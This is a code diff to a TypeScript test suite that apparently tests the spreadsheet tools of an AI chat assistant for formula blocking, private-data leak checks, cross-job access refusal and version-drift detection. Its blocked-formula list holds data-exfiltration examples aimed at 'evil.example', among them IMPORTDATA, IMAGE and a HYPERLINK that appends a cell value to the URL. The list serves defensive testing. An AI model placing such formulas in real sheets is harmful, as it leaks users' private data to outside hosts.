@@ -60,8 +60,12 @@ interface FakeTab {
   frozenRowCount?: number;
   frozenColumnCount?: number;
   rows: (string | number | boolean | null)[][];
+  rawCells: Set<string>;
   notes: string[];
   hyperlinks: string[];
+  dropdownChoices: string[];
+  customNumberPatterns: string[];
+  conditionalFormats: Record<string, unknown>[];
 }
 
 interface FakeSpreadsheet {
@@ -86,14 +90,17 @@ let failCreateAfterDrivePost = false;
 let failNextWriteStatus: number | 'network' | undefined;
 let failNextBatchStatus: number | 'network' | undefined;
 let mutateSheetOnExport = false;
+let mutateSheetDuringPrivacyRead = false;
+let omitDriveVersion = false;
 
 const spreadsheets = new Map<string, FakeSpreadsheet>();
 const seenAuthByOrigin: Array<{ origin: string; auth: string | null }> = [];
 
-const members = [
+const defaultMembers = [
   { key: 'whatsapp:22', isPrincipal: false },
   { key: 'whatsapp:11', isPrincipal: true },
 ];
+let currentMembers = [...defaultMembers];
 
 registerChannelAdapter('whatsapp', {
   factory: () => ({
@@ -104,7 +111,7 @@ registerChannelAdapter('whatsapp', {
     teardown: async () => {},
     isConnected: () => true,
     deliver: async () => undefined,
-    fetchGroupMembers: async (platformId: string) => ({ platformId, name: 'Budget Squad', members }),
+    fetchGroupMembers: async (platformId: string) => ({ platformId, name: 'Budget Squad', members: currentMembers }),
   }),
 });
 
@@ -152,6 +159,23 @@ function bumpModified(fileId: string): void {
   drive.edit(fileId, 'assistant@example.com', `2026-12-27T12:00:${String(revTick).padStart(2, '0')}.000Z`);
 }
 
+function emptyTab(sheetId: number, title: string, index: number): FakeTab {
+  return {
+    sheetId,
+    title,
+    index,
+    rowCount: 1000,
+    columnCount: 26,
+    rows: [],
+    rawCells: new Set<string>(),
+    notes: [],
+    hyperlinks: [],
+    dropdownChoices: [],
+    customNumberPatterns: [],
+    conditionalFormats: [],
+  };
+}
+
 function resolveTabForRange(sheet: FakeSpreadsheet, rawRange: string): FakeTab {
   const parsed = parseA1Range(rawRange);
   if (parsed.sheetName === undefined) return sheet.tabs[0]!;
@@ -162,9 +186,9 @@ function resolveTabForRange(sheet: FakeSpreadsheet, rawRange: string): FakeTab {
   return found;
 }
 
-function cellToPrivacyJson(cell: string | number | boolean | null): Record<string, unknown> {
+function cellToPrivacyJson(cell: string | number | boolean | null, isRaw = false): Record<string, unknown> {
   if (cell === null) return {};
-  if (typeof cell === 'string' && cell.startsWith('=')) {
+  if (!isRaw && typeof cell === 'string' && cell.startsWith('=')) {
     const hyperlinkMatch = /HYPERLINK\(\s*"([^"]+)"/iu.exec(cell);
     return {
       formattedValue: cell,
@@ -195,6 +219,9 @@ beforeEach(async () => {
   failNextWriteStatus = undefined;
   failNextBatchStatus = undefined;
   mutateSheetOnExport = false;
+  mutateSheetDuringPrivacyRead = false;
+  omitDriveVersion = false;
+  currentMembers = [...defaultMembers];
 
   drive = new FakeDrive('assistant@example.com');
   drive.addAccount('principal@example.com');
@@ -247,7 +274,7 @@ beforeEach(async () => {
     now,
     now,
   );
-  await refreshChatRoster('budget', members);
+  await refreshChatRoster('budget', currentMembers);
   await setChatMemberEmail('budget', 'whatsapp:22', 'mira@example.com', 'main');
 
   job = (await resolveSession('job', 'budget', null, 'shared')).session;
@@ -299,16 +326,7 @@ beforeEach(async () => {
               replies.push({});
             } else if ('addSheet' in req) {
               const p = (req.addSheet as { properties: { title: string; index?: number } }).properties;
-              const created: FakeTab = {
-                sheetId: sheet.nextSheetId++,
-                title: p.title,
-                index: p.index ?? sheet.tabs.length,
-                rowCount: 1000,
-                columnCount: 26,
-                rows: [],
-                notes: [],
-                hyperlinks: [],
-              };
+              const created = emptyTab(sheet.nextSheetId++, p.title, p.index ?? sheet.tabs.length);
               sheet.tabs.push(created);
               replies.push({
                 addSheet: { properties: { sheetId: created.sheetId, title: created.title, index: created.index } },
@@ -326,19 +344,53 @@ beforeEach(async () => {
               };
               const src = sheet.tabs.find((t) => t.sheetId === dup.sourceSheetId)!;
               const copy: FakeTab = {
-                sheetId: sheet.nextSheetId++,
-                title: dup.newSheetName ?? `Copy of ${src.title}`,
-                index: dup.insertSheetIndex ?? sheet.tabs.length,
+                ...emptyTab(
+                  sheet.nextSheetId++,
+                  dup.newSheetName ?? `Copy of ${src.title}`,
+                  dup.insertSheetIndex ?? sheet.tabs.length,
+                ),
                 rowCount: src.rowCount,
                 columnCount: src.columnCount,
                 rows: src.rows.map((r) => [...r]),
                 notes: [...src.notes],
                 hyperlinks: [...src.hyperlinks],
+                dropdownChoices: [...src.dropdownChoices],
+                customNumberPatterns: [...src.customNumberPatterns],
+                conditionalFormats: [...src.conditionalFormats],
               };
               sheet.tabs.push(copy);
               replies.push({
                 duplicateSheet: { properties: { sheetId: copy.sheetId, title: copy.title, index: copy.index } },
               });
+            } else if ('setDataValidation' in req) {
+              const dv = req.setDataValidation as {
+                range: { sheetId: number };
+                rule: { condition: { values?: Array<{ userEnteredValue: string }> } };
+              };
+              const tab = sheet.tabs.find((t) => t.sheetId === dv.range.sheetId);
+              if (tab && Array.isArray(dv.rule.condition.values)) {
+                tab.dropdownChoices.push(...dv.rule.condition.values.map((v) => v.userEnteredValue));
+              }
+              replies.push({});
+            } else if ('addConditionalFormatRule' in req) {
+              const cf = req.addConditionalFormatRule as {
+                rule: { ranges: Array<{ sheetId: number }>; booleanRule: unknown };
+              };
+              const tab = sheet.tabs.find((t) => t.sheetId === cf.rule.ranges[0]?.sheetId);
+              if (tab) tab.conditionalFormats.push({ booleanRule: cf.rule.booleanRule });
+              replies.push({});
+            } else if (
+              'repeatCell' in req &&
+              (req.repeatCell as { fields?: string }).fields === 'userEnteredFormat.numberFormat'
+            ) {
+              const rc = req.repeatCell as {
+                range: { sheetId: number };
+                cell: { userEnteredFormat?: { numberFormat?: { pattern?: string } } };
+              };
+              const tab = sheet.tabs.find((t) => t.sheetId === rc.range.sheetId);
+              const pattern = rc.cell.userEnteredFormat?.numberFormat?.pattern;
+              if (tab && typeof pattern === 'string') tab.customNumberPatterns.push(pattern);
+              replies.push({});
             } else {
               replies.push({});
             }
@@ -367,11 +419,19 @@ beforeEach(async () => {
               return Response.json({ error: { message: `HTTP ${fail}` } }, { status: fail });
             }
             const incoming = (body?.values as (string | number | boolean | null)[][]) ?? [];
+            const isRawInput = url.searchParams.get('valueInputOption') === 'RAW';
             sheet.writeCount += 1;
             const parsed = parseA1Range(range);
             if (isAppend) {
-              const startRow = tab.rows.length + 1;
-              tab.rows.push(...incoming);
+              const startRowIdx = tab.rows.length;
+              const startRow = startRowIdx + 1;
+              for (let r = 0; r < incoming.length; r += 1) {
+                const srcRow = incoming[r]!;
+                tab.rows.push([...srcRow]);
+                if (isRawInput) {
+                  for (let c = 0; c < srcRow.length; c += 1) tab.rawCells.add(`${startRowIdx + r}:${c}`);
+                }
+              }
               bumpModified(sheetId);
               const cols = incoming.reduce((m, r) => Math.max(m, r.length), 0);
               const cells = incoming.reduce((s, r) => s + r.length, 0);
@@ -394,6 +454,9 @@ beforeEach(async () => {
               for (let c = 0; c < srcRow.length; c += 1) {
                 while (row.length < startColIdx + c) row.push(null);
                 row[startColIdx + c] = srcRow[c]!;
+                const coord = `${startRowIdx + r}:${startColIdx + c}`;
+                if (isRawInput) tab.rawCells.add(coord);
+                else tab.rawCells.delete(coord);
               }
             }
             bumpModified(sheetId);
@@ -429,6 +492,10 @@ beforeEach(async () => {
 
         // GET spreadsheet metadata or includeGridData privacy snapshot
         const includeGrid = url.searchParams.get('includeGridData') === 'true';
+        if (includeGrid && mutateSheetDuringPrivacyRead) {
+          mutateSheetDuringPrivacyRead = false;
+          drive.bumpVersion(sheet.id);
+        }
         return Response.json({
           spreadsheetId: sheet.id,
           properties: { title: sheet.title, locale: 'en_US', timeZone: 'America/Los_Angeles' },
@@ -446,16 +513,39 @@ beforeEach(async () => {
             },
             ...(includeGrid
               ? {
+                  ...(tab.conditionalFormats.length > 0 ? { conditionalFormats: tab.conditionalFormats } : {}),
                   data: [
                     {
                       rowData: [
-                        ...tab.rows.map((row) => ({ values: row.map(cellToPrivacyJson) })),
-                        ...(tab.notes.length > 0 || tab.hyperlinks.length > 0
+                        ...tab.rows.map((row, rIdx) => ({
+                          values: row.map((cell, cIdx) => cellToPrivacyJson(cell, tab.rawCells.has(`${rIdx}:${cIdx}`))),
+                        })),
+                        ...(tab.notes.length > 0 ||
+                        tab.hyperlinks.length > 0 ||
+                        tab.dropdownChoices.length > 0 ||
+                        tab.customNumberPatterns.length > 0
                           ? [
                               {
                                 values: [
                                   ...tab.notes.map((note) => ({ note })),
                                   ...tab.hyperlinks.map((hyperlink) => ({ hyperlink })),
+                                  ...(tab.dropdownChoices.length > 0
+                                    ? [
+                                        {
+                                          dataValidation: {
+                                            condition: {
+                                              type: 'ONE_OF_LIST',
+                                              values: tab.dropdownChoices.map((userEnteredValue) => ({
+                                                userEnteredValue,
+                                              })),
+                                            },
+                                          },
+                                        },
+                                      ]
+                                    : []),
+                                  ...tab.customNumberPatterns.map((pattern) => ({
+                                    userEnteredFormat: { numberFormat: { pattern } },
+                                  })),
                                 ],
                               },
                             ]
@@ -493,18 +583,7 @@ beforeEach(async () => {
               title: made.name ?? '',
               requestKey: payload.appProperties?.gws_ea_job_request,
               nextSheetId: 1,
-              tabs: [
-                {
-                  sheetId: 0,
-                  title: 'Sheet1',
-                  index: 0,
-                  rowCount: 1000,
-                  columnCount: 26,
-                  rows: [],
-                  notes: [],
-                  hyperlinks: [],
-                },
-              ],
+              tabs: [emptyTab(0, 'Sheet1', 0)],
               batchRequests: [],
               writeCount: 0,
             });
@@ -529,7 +608,7 @@ beforeEach(async () => {
         if (tail === 'export') {
           if (mutateSheetOnExport) {
             mutateSheetOnExport = false;
-            bumpModified(fileId);
+            drive.bumpVersion(fileId);
           }
           const bytes = await drive.exportFile(fileId, url.searchParams.get('mimeType') ?? 'application/pdf');
           return new Response(bytes, { status: 200, headers: { 'content-type': 'application/pdf' } });
@@ -565,9 +644,10 @@ beforeEach(async () => {
         }
         if (tail === '') {
           const file = await drive.getFile(fileId);
-          return file
-            ? Response.json({ ...file, capabilities: { canShare: file.canShare } })
-            : Response.json({}, { status: 404 });
+          if (!file) return Response.json({}, { status: 404 });
+          const payload = { ...file, capabilities: { canShare: file.canShare } };
+          if (omitDriveVersion) delete (payload as { version?: string }).version;
+          return Response.json(payload);
         }
       }
       if (url.pathname.startsWith('/drive/v2/permissionIds/')) {
@@ -754,18 +834,7 @@ it('reads owned and accessible outside spreadsheets with untrusted framing, form
     id: outsideId,
     title: 'External Sheet',
     nextSheetId: 1,
-    tabs: [
-      {
-        sheetId: 0,
-        title: 'Data',
-        index: 0,
-        rowCount: 100,
-        columnCount: 10,
-        rows: [['Hello', 'World']],
-        notes: [],
-        hyperlinks: [],
-      },
-    ],
+    tabs: [{ ...emptyTab(0, 'Data', 0), rowCount: 100, columnCount: 10, rows: [['Hello', 'World']] }],
     batchRequests: [],
     writeCount: 0,
   });
@@ -791,11 +860,14 @@ it('enforces formula safety, HYPERLINK link access, effective ACL after public s
     accepted(await request(job, 'sheet_create', { title: 'Tracker', headers: ['Name', 'Value'] })).file,
   );
 
-  // Blocked external-fetch formulas and dynamic HYPERLINK
+  // Blocked external-fetch formulas, INDIRECT, GOOGLEFINANCE, Named Functions, and dynamic HYPERLINK
   for (const formula of [
     '=IMPORTRANGE("https://docs.google.com/spreadsheets/d/x", "A1")',
     '=IMPORTDATA("https://evil.example/leak")',
     '=IMAGE("https://evil.example/pixel.png")',
+    '=INDIRECT("A1")',
+    '=GOOGLEFINANCE("NASDAQ:GOOG", "price")',
+    '=MY_NAMED_EXFIL(A2)',
     '=HYPERLINK("https://evil.example/" & A2, "Go")',
   ]) {
     expect(
@@ -966,7 +1038,7 @@ it('applies all 7 sheet_format operations on the selected tab and enforces dropd
     ),
   ).toContain('private address');
 
-  // Conditional format with blocked CUSTOM_FORMULA is refused
+  // Conditional format with blocked CUSTOM_FORMULA or formula inside TEXT_CONTAINS is refused
   expect(
     refused(
       await request(job, 'sheet_format', {
@@ -982,6 +1054,21 @@ it('applies all 7 sheet_format operations on the selected tab and enforces dropd
       }),
     ),
   ).toContain('blocked');
+  expect(
+    refused(
+      await request(job, 'sheet_format', {
+        file,
+        sheet: budgetTab.sheetId,
+        operations: [
+          {
+            op: 'conditional_format',
+            range: 'B2:B10',
+            rule: { type: 'TEXT_CONTAINS', value: '=SUM(A1:A5)' },
+          },
+        ],
+      }),
+    ),
+  ).toContain('cannot be a formula');
 
   // Conditional format with private text in rule value is refused
   expect(
@@ -1165,9 +1252,7 @@ it('refuses all 5 sheet actions from external-chat and refuses mutating outside 
     id: outsideId,
     title: 'Someone Elses Sheet',
     nextSheetId: 1,
-    tabs: [
-      { sheetId: 0, title: 'Sheet1', index: 0, rowCount: 100, columnCount: 10, rows: [], notes: [], hyperlinks: [] },
-    ],
+    tabs: [{ ...emptyTab(0, 'Sheet1', 0), rowCount: 100, columnCount: 10 }],
     batchRequests: [],
     writeCount: 0,
   });
@@ -1218,5 +1303,132 @@ it('refuses all 5 sheet actions from external-chat and refuses mutating outside 
   expect(refused(await request(job, 'sheet_read', { file: ownedDocId }))).toContain('not a sheet');
   expect(refused(await request(job, 'sheet_write', { file: ownedDocId, range: 'A1:A1', rows: [['x']] }))).toContain(
     'not a sheet',
+  );
+});
+
+it('enforces affirmative outside-file read auth in principal-only chats and blocks cross-job sheet reads (P0 #1)', async () => {
+  // Switch chat roster to principal-only so non-principal list is empty!
+  currentMembers = [{ key: 'whatsapp:11', isPrincipal: true }];
+  await refreshChatRoster('budget', currentMembers);
+
+  // Unshared assistant-owned outside sheet -> refused in principal-only chat
+  const unshared = await drive.createFile({ name: 'Assistant Private Sheet', mimeType: SPREADSHEET_MIME_TYPE });
+  spreadsheets.set(unshared.id, {
+    id: unshared.id,
+    title: 'Assistant Private Sheet',
+    nextSheetId: 1,
+    tabs: [{ ...emptyTab(0, 'Sheet1', 0), rows: [['Secret']] }],
+    batchRequests: [],
+    writeCount: 0,
+  });
+  expect(refused(await request(job, 'sheet_read', { file: unshared.id }))).toContain('principal has access');
+
+  // Cross-job sheet owned by another job -> refused even if principal has Drive access!
+  const otherJobFile = await drive.createFile({ name: 'Other Job Sheet', mimeType: SPREADSHEET_MIME_TYPE });
+  await drive.createPermission(otherJobFile.id, {
+    type: 'user',
+    emailAddress: 'principal@example.com',
+    role: 'writer',
+  });
+  spreadsheets.set(otherJobFile.id, {
+    id: otherJobFile.id,
+    title: 'Other Job Sheet',
+    nextSheetId: 1,
+    tabs: [{ ...emptyTab(0, 'Sheet1', 0), rows: [['Other']] }],
+    batchRequests: [],
+    writeCount: 0,
+  });
+  const now = new Date().toISOString();
+  await createAgentGroup({
+    id: 'other-job',
+    name: 'Other Job',
+    folder: 'other-job',
+    agent_provider: null,
+    created_at: now,
+  });
+  await createMessagingGroup({
+    id: 'other-chat',
+    channel_type: 'whatsapp',
+    instance: 'whatsapp',
+    platform_id: 'other@g.us',
+    name: 'Other Chat',
+    is_group: 1,
+    unknown_sender_policy: 'public',
+    created_at: now,
+  });
+  await getDb().run(
+    "INSERT INTO gws_ea_chats(messaging_group_id,state,serving_agent_group_id,principal_present,placed_nowhere,created_at,updated_at) VALUES('other-chat','job','other-job',1,1,?,?)",
+    now,
+    now,
+  );
+  await getDb().run(
+    "INSERT INTO gws_ea_job_agents(agent_group_id,messaging_group_id,state,created_at,updated_at) VALUES('other-job','other-chat','active',?,?)",
+    now,
+    now,
+  );
+  await getDb().run(
+    "INSERT INTO gws_ea_job_files(file_id,agent_group_id,kind,title,had_chat_cleared_content,created_at) VALUES(?,'other-job','sheet','Other Job Sheet',0,?)",
+    otherJobFile.id,
+    now,
+  );
+  expect(refused(await request(job, 'sheet_read', { file: otherJobFile.id }))).toContain('another job');
+
+  // Outside sheet affirmatively shared with the principal -> allowed in principal-only chat!
+  await drive.createPermission(unshared.id, {
+    type: 'user',
+    emailAddress: 'principal@example.com',
+    role: 'reader',
+  });
+  const allowed = accepted(await request(job, 'sheet_read', { file: unshared.id }));
+  expect(allowed.title).toBe('Assistant Private Sheet');
+});
+
+it('blocks external sharing when private text exists only in dropdown choices, conditional-format rules, or custom number-format patterns, and rejects externally tainted formulas + version drift (P0 #2/#3, P1 #8)', async () => {
+  await addPrivateValue({ kind: 'address', value: '123 Secret Lane', label: 'Home' });
+
+  // (a) Private text ONLY in a dropdown validation choice
+  const dropdownSheet = String(accepted(await request(job, 'sheet_create', { title: 'Dropdown Sheet' })).file);
+  spreadsheets.get(dropdownSheet)!.tabs[0]!.dropdownChoices.push('123 Secret Lane');
+  expect(
+    refused(await request(job, 'workspace_share', { file: dropdownSheet, audience: 'anyone', role: 'reader' })),
+  ).toContain('private address');
+
+  // (b) Private text ONLY in a conditional-format rule
+  const cfSheet = String(accepted(await request(job, 'sheet_create', { title: 'CF Sheet' })).file);
+  spreadsheets.get(cfSheet)!.tabs[0]!.conditionalFormats.push({
+    booleanRule: { condition: { type: 'TEXT_CONTAINS', values: [{ userEnteredValue: '123 Secret Lane' }] } },
+  });
+  expect(
+    refused(await request(job, 'workspace_share', { file: cfSheet, audience: 'anyone', role: 'reader' })),
+  ).toContain('private address');
+
+  // (c) Private text ONLY in a custom number-format pattern
+  const patternSheet = String(accepted(await request(job, 'sheet_create', { title: 'Pattern Sheet' })).file);
+  spreadsheets.get(patternSheet)!.tabs[0]!.customNumberPatterns.push('"123 Secret Lane"0');
+  expect(
+    refused(await request(job, 'workspace_share', { file: patternSheet, audience: 'anyone', role: 'reader' })),
+  ).toContain('private address');
+
+  // Externally added disallowed/Named formula blocks sheet_write, workspace_share, AND workspace_export_pdf!
+  const tainted = String(accepted(await request(job, 'sheet_create', { title: 'Tainted Sheet' })).file);
+  spreadsheets.get(tainted)!.tabs[0]!.rows.push(['=MY_NAMED_EXFIL(A2)']);
+  expect(
+    refused(await request(job, 'sheet_write', { file: tainted, range: 'Sheet1!B1:B1', rows: [['ok']] })),
+  ).toContain('disallowed formula');
+  expect(
+    refused(await request(job, 'workspace_share', { file: tainted, audience: 'anyone', role: 'reader' })),
+  ).toContain('disallowed formula');
+  expect(refused(await request(job, 'workspace_export_pdf', { file: tainted }))).toContain('disallowed formula');
+
+  // P1 #8: Drive version bracketing around readAllForPrivacy catches mid-inspection edits and missing version!
+  const clean = String(accepted(await request(job, 'sheet_create', { title: 'Versioned Sheet' })).file);
+  mutateSheetDuringPrivacyRead = true;
+  expect(refused(await request(job, 'workspace_export_pdf', { file: clean }, 'pdf-inspect-race'))).toContain(
+    'changed while inspecting',
+  );
+
+  omitDriveVersion = true;
+  expect(refused(await request(job, 'workspace_export_pdf', { file: clean }, 'pdf-no-version'))).toContain(
+    'version needed',
   );
 });
